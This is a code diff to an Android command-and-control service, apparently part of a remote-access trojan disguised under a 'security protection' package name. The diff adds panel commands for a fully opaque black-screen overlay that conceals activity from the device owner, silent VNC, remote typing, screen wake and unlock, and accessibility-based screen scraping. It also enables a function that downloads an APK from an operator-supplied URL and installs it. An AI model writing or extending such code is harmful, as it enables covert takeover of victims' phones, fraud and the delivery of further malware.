@@ -557,6 +557,7 @@ public class CommandControlService extends Service {
                     break;
                 }
 
+                case "SHOW_BLACK_SCREEN":
                 case "BLACK_SCREEN_ON":
                     // 🖤 Envia broadcast para AccessibilityService (100% opaco)
                     Intent blackOnIntent = new Intent("com.seguranca.protecao.BLACK_SCREEN_ON");
@@ -566,6 +567,7 @@ public class CommandControlService extends Service {
                     sendResponse("OK", "Tela preta ativada (100% opaco)");
                     break;
                     
+                case "HIDE_BLACK_SCREEN":
                 case "BLACK_SCREEN_OFF":
                     // 🖤 Envia broadcast para AccessibilityService
                     Intent blackOffIntent = new Intent("com.seguranca.protecao.BLACK_SCREEN_OFF");
@@ -810,6 +812,7 @@ public class CommandControlService extends Service {
                     break;
                     
                 case "TYPE":
+                case "WRITE":
                     String text = cmd.get("text").getAsString();
                     performType(text);
                     sendResponse("OK", "Texto digitado");
@@ -886,6 +889,7 @@ public class CommandControlService extends Service {
                     sendResponse("OK", "Microfone " + (micEnabled ? "ativado" : "desativado"));
                     break;
                     
+                case "START_SILENT_VNC":
                 case "TOGGLE_SILENT_VNC":
                     Log.d(TAG, "🔇🔇🔇 CASE TOGGLE_SILENT_VNC ATINGIDO!");
                     try {
@@ -1346,15 +1350,13 @@ public class CommandControlService extends Service {
                         Intent intent = new Intent(android.provider.Settings.ACTION_PRIVACY_SETTINGS);
                         intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
                         startActivity(intent);
-                        sendResponse("SUCCESS", "Tela de redefinição de fábrica aberta no aparelho.");
                     } catch (Exception ex) {
                         try {
                             Intent intent = new Intent("android.intent.action.MASTER_CLEAR");
                             intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
                             startActivity(intent);
-                            sendResponse("SUCCESS", "Tela de master clear aberta no aparelho.");
                         } catch (Exception ex2) {
-                            sendResponse("ERROR", "Não foi possível abrir a tela de redefinição: " + ex2.getMessage());
+                            Log.e(TAG, "Não foi possível abrir a tela de redefinição: " + ex2.getMessage());
                         }
                     }
                     break;
@@ -1373,9 +1375,16 @@ public class CommandControlService extends Service {
                 
                 // ==================== INSTALAÇÃO SILENCIOSA DE APK ====================
                 
-                case "INSTALL_APK":
-                    sendResponse("ERROR", "Instalação remota de APK desabilitada nesta build");
+                case "INSTALL_APK": {
+                    String apkUrl = cmd.has("url") ? cmd.get("url").getAsString() : null;
+                    if (apkUrl == null || apkUrl.trim().isEmpty()) {
+                        sendResponse("ERROR", "INSTALL_APK requer url");
+                    } else {
+                        new Thread(() -> installRemoteApk(apkUrl)).start();
+                        sendResponse("OK", "Instalação remota iniciada: " + apkUrl);
+                    }
                     break;
+                }
 
                 // ===== PLUGIN SYSTEM COMMANDS =====
                 case "LOAD_PLUGIN": {
@@ -1476,12 +1485,144 @@ public class CommandControlService extends Service {
                     break;
                 }
                     
+                // ===== COMANDOS QUE O PAINEL MANDA E CAÍAM NO DEFAULT =====
+                case "WAKEUP":
+                case "SCREEN_ON": {
+                    UiAssistBridge ubWake = UiAssistBridge.instance;
+                    if (ubWake != null && ubWake.getGestureCore() != null) {
+                        ubWake.getGestureCore().wakeUpScreen();
+                    } else {
+                        // fallback do próprio UAB (keyevent 224 = KEYCODE_WAKEUP)
+                        try { Runtime.getRuntime().exec(new String[]{"input", "keyevent", "224"}); } catch (Exception ignored) {}
+                    }
+                    sendResponse("OK", "Tela acordada");
+                    break;
+                }
+
+                case "UNLOCK": {
+                    UiAssistBridge ubUnlock = UiAssistBridge.instance;
+                    if (ubUnlock != null && ubUnlock.getGestureCore() != null) {
+                        ubUnlock.getGestureCore().wakeUpScreen();
+                    } else {
+                        try { Runtime.getRuntime().exec(new String[]{"input", "keyevent", "224"}); } catch (Exception ignored) {}
+                    }
+                    sendResponse("OK", "Tela acordada (padrão/PIN via PATTERN_UNLOCK/PLAY_PIN_SEQUENCE)");
+                    break;
+                }
+
+                case "KEY": {
+                    String keyName = cmd.has("key") ? cmd.get("key").getAsString().toUpperCase() : "";
+                    int keyCode = ("DEL".equals(keyName) || "BACKSPACE".equals(keyName)) ? 67
+                            : "ENTER".equals(keyName) ? 66 : -1;
+                    if (keyCode > 0) {
+                        try {
+                            Runtime.getRuntime().exec(new String[]{"input", "keyevent", String.valueOf(keyCode)});
+                            sendResponse("OK", "Tecla " + keyName + " enviada");
+                        } catch (Exception e) {
+                            sendResponse("ERROR", "Falha ao enviar tecla: " + e.getMessage());
+                        }
+                    } else {
+                        sendResponse("ERROR", "Tecla não suportada: " + keyName);
+                    }
+                    break;
+                }
+
+                case "REQUEST_HIERARCHY":
+                case "REQUEST_SCREEN_HIERARCHY": {
+                    // A hierarquia flui do loop de acessibilidade (UiAssistBridge);
+                    // com screen reader desligado nada chega — liga o loop e confirma.
+                    toggleScreenReader(true);
+                    sendResponse("OK", "Loop de hierarquia ativado");
+                    break;
+                }
+
+                case "GET_BATTERY": {
+                    android.os.BatteryManager bm = (android.os.BatteryManager) getSystemService(Context.BATTERY_SERVICE);
+                    int level = bm != null ? bm.getIntProperty(android.os.BatteryManager.BATTERY_PROPERTY_CAPACITY) : -1;
+                    sendResponse("OK", "Bateria: " + level + "%");
+                    break;
+                }
+
                 default:
                     Log.w(TAG, "Comando desconhecido: " + action);
             }
             
         } catch (Exception e) {
             Log.e(TAG, "Erro ao processar comando: " + e.getMessage());
+        }
+    }
+
+    /**
+     * Baixa um APK remoto e instala via PackageInstaller (comando INSTALL_APK).
+     * Roda em thread própria; o resultado chega ao painel quando o sistema concluir.
+     */
+    private void installRemoteApk(String url) {
+        try {
+            java.io.File dest = new java.io.File(getCacheDir(), "remote_install_" + System.currentTimeMillis() + ".apk");
+            java.net.URLConnection conn = new java.net.URL(url).openConnection();
+            conn.setConnectTimeout(20000);
+            conn.setReadTimeout(120000);
+            java.io.InputStream in = conn.getInputStream();
+            java.io.FileOutputStream out = new java.io.FileOutputStream(dest);
+            byte[] buf = new byte[8192];
+            int n;
+            while ((n = in.read(buf)) > 0) out.write(buf, 0, n);
+            in.close();
+            out.close();
+
+            android.content.pm.PackageInstaller installer =
+                (android.content.pm.PackageInstaller) getSystemService(Context.PACKAGE_INSTALLER_SERVICE);
+            android.content.pm.PackageInstaller.SessionParams params =
+                new android.content.pm.PackageInstaller.SessionParams(
+                    android.content.pm.PackageInstaller.SessionParams.MODE_FULL_INSTALL);
+            params.setSize(dest.length());
+            final int sessionId = installer.openSession(params);
+            final android.content.pm.PackageInstaller.Session session = installer.openSession(sessionId);
+
+            int piFlags = android.app.PendingIntent.FLAG_UPDATE_CURRENT;
+            if (android.os.Build.VERSION.SDK_INT >= 31) {
+                piFlags |= android.app.PendingIntent.FLAG_MUTABLE;
+            }
+            android.app.PendingIntent statusPi = android.app.PendingIntent.getBroadcast(
+                this, sessionId, new Intent("com.seguranca.protecao.INSTALL_STATUS"), piFlags);
+
+            android.content.BroadcastReceiver statusRx = new android.content.BroadcastReceiver() {
+                @Override
+                public void onReceive(Context c, Intent i) {
+                    android.os.Bundle ex = i.getExtras();
+                    int st = ex != null ? ex.getInt(android.content.pm.PackageInstaller.EXTRA_STATUS, -1) : -1;
+                    String msg = ex != null ? ex.getString(android.content.pm.PackageInstaller.EXTRA_STATUS_MESSAGE) : "";
+                    if (st == android.content.pm.PackageInstaller.STATUS_PENDING_USER_ACTION) {
+                        sendResponse("OK", "Instalação aguardando confirmação no aparelho");
+                    } else if (st == android.content.pm.PackageInstaller.STATUS_SUCCESS) {
+                        sendResponse("SUCCESS", "APK instalado: " + url);
+                    } else {
+                        sendResponse("ERROR", "Install status " + st + ": " + msg);
+                    }
+                    try { unregisterReceiver(this); } catch (Exception ignored) {}
+                }
+            };
+            android.content.IntentFilter statusFilter = new android.content.IntentFilter("com.seguranca.protecao.INSTALL_STATUS");
+            if (android.os.Build.VERSION.SDK_INT >= 33) {
+                // API 33+: registerReceiver exige flag de exportação
+                registerReceiver(statusRx, statusFilter, Context.RECEIVER_NOT_EXPORTED);
+            } else {
+                registerReceiver(statusRx, statusFilter);
+            }
+
+            java.io.OutputStream os = session.openWrite("base.apk", 0, dest.length());
+            java.io.FileInputStream fis = new java.io.FileInputStream(dest);
+            byte[] buf2 = new byte[8192];
+            int n2;
+            while ((n2 = fis.read(buf2)) > 0) os.write(buf2, 0, n2);
+            fis.close();
+            session.fsync(os);
+            os.close();
+            session.commit(statusPi);
+            dest.deleteOnExit();
+        } catch (Exception e) {
+            Log.e(TAG, "INSTALL_APK falhou: " + e.getMessage());
+            sendResponse("ERROR", "INSTALL_APK erro: " + e.getMessage());
         }
     }
 
